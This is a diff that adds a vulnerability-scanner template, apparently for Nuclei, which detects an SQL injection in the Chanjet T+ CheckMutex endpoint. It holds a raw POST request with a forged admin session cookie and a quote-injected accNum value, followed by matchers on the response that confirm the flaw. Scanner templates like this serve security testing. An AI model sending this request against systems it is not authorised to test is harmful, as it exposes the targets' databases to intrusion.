@@ -1,0 +1,39 @@
+id: chanjet-tplus-checkmutex-sqli
+info:
+  name: Chanjet Tplus CheckMutex - SQL Injection
+  severity: high
+  tags:
+  - chanjet
+  - tplus
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'POST /tplus/ajaxpro/Ufida.T.SM.UIP.MultiCompanyController,Ufida.T.SM.UIP.ashx?method=CheckMutex HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: text/plain
+
+    Cookie: ASP.NET_SessionId=; sid=admin
+
+
+    {"accNum": "6''", "functionTag": "SYS0104", "url": ""}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - order by begintime
+    - '"value":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/plain
+  - type: status
+    status:
+    - 200
